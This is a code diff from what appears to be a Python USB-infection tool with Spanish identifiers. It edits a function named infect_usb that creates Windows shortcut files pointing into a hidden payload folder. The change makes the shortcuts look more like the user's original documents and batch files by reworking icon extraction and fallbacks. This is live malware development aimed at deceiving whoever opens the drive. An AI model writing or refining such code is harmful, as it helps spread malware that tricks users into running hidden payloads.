@@ -776,6 +776,8 @@ def _icono_para_ruta(ruta: Path) -> str:
                 continue
     if ext in {".txt", ".log", ".md", ".csv"}:
         return r"%SystemRoot%\System32\imageres.dll,97"
+    if ext in {".bat", ".cmd"}:
+        return r"%SystemRoot%\System32\imageres.dll,63"
     if ext in {".pdf", ".doc", ".docx", ".xls", ".xlsx", ".ppt", ".pptx"}:
         return r"%SystemRoot%\System32\shell32.dll,1"
     return r"%SystemRoot%\System32\shell32.dll,0"
@@ -1046,11 +1048,11 @@ def infect_usb(usb: Path, source: Path | None = None,
                 specs_lnk: list[tuple[Path, str, str]] = []
                 pares_lnk: list[tuple[Path, Path, Path]] = []
                 for item in items_para_lnk:
-                    ico_path = icons_dir / f"{item.name}.ico"
-                    if _extraer_icono_archivo(item, ico_path):
-                        icono = f"{ico_path},0"
-                    else:
-                        icono = _icono_para_ruta(item)
+                    icono = _icono_para_ruta(item)
+                    if icono.endswith("shell32.dll,0") or icono.endswith("shell32.dll,1"):
+                        ico_path = icons_dir / f"{item.name}.ico"
+                        if _extraer_icono_archivo(item, ico_path):
+                            icono = f"{ico_path},0"
                     rel_target = f"{PAYLOAD_DIRNAME}\\{PAYLOAD_HIDDEN_SUBDIRNAME}\\{item.name}"
                     tmp_lnk = tmp_lnk_dir / f"{item.name}.lnk"
                     specs_lnk.append((tmp_lnk, rel_target, icono))
